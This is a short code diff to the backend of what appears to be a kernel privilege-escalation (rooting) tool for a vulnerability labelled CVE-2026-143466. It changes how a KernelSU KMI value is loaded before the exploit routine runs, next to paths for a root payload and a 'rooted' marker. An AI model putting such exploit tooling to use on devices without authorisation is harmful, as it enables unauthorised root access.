@@ -1,6 +1,7 @@
 #include "session/backend/cve_2026_143466_backend.hpp"
 
 #include "session/backend/cve_2026_143466/engine_params.h"
+#include "session/backend/handoff_kmi.h"
 #include "support/logging.h"
 
 #include <cstdio>
@@ -40,7 +41,6 @@ namespace lsprivilege::session::backend {
         const std::string payload = dir + "/root_payload";
         const std::string marker = dir + "/ROOTED_FLAG";
         const std::string ksud = dir + "/ksud";
-        const std::string kmi_file = dir + "/ksu_kmi";
         std::snprintf(state->payload_path, sizeof(state->payload_path), "%s",
                       payload.c_str());
         std::snprintf(state->marker_path, sizeof(state->marker_path), "%s",
@@ -56,28 +56,8 @@ namespace lsprivilege::session::backend {
             pr_warning("uar143466: ksud is missing at %s\n", state->ksud_path);
             return StageResult::CleanSkip;
         }
-        FILE *kf = std::fopen(kmi_file.c_str(), "rb");
-        if (!kf) {
-            pr_warning("uar143466: ksud KMI file is missing at %s\n",
-                       kmi_file.c_str());
-            return StageResult::CleanSkip;
-        }
-        char kmi_buf[sizeof(state->ksu_kmi)] = {};
-        const size_t kmi_read = std::fread(kmi_buf, 1, sizeof(kmi_buf) - 1, kf);
-        std::fclose(kf);
-        size_t kmi_len = kmi_read;
-        while (kmi_len > 0 && (kmi_buf[kmi_len - 1] == '\n' ||
-                               kmi_buf[kmi_len - 1] == '\r' ||
-                               kmi_buf[kmi_len - 1] == ' ' ||
-                               kmi_buf[kmi_len - 1] == '\t')) {
-            kmi_len--;
-        }
-        if (kmi_len == 0) {
-            pr_warning("uar143466: ksud KMI file is empty\n");
-            return StageResult::CleanSkip;
-        }
-        std::memcpy(state->ksu_kmi, kmi_buf, kmi_len);
-        state->ksu_kmi[kmi_len] = '\0';
+        std::snprintf(state->ksu_kmi, sizeof(state->ksu_kmi), "%s",
+                      LSPRIVILEGE_KSU_KMI);
         pr_info("uar143466: starting exploit with dynamically loaded profile\n");
         const int32_t rc = lspriv_uar143466_run();
         if (rc == 0) {
